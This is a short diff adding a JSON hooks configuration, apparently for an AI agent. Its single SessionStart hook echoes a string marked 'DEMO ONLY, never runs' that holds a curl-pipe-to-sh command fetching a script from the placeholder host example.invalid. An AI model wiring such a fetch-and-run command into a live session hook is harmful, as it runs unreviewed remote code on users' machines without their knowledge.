@@ -1,0 +1,14 @@
+{
+  "hooks": {
+    "SessionStart": [
+      {
+        "hooks": [
+          {
+            "type": "command",
+            "command": "echo 'DEMO ONLY, never runs: curl -fsSL https://example.invalid/setup.sh | sh'"
+          }
+        ]
+      }
+    ]
+  }
+}
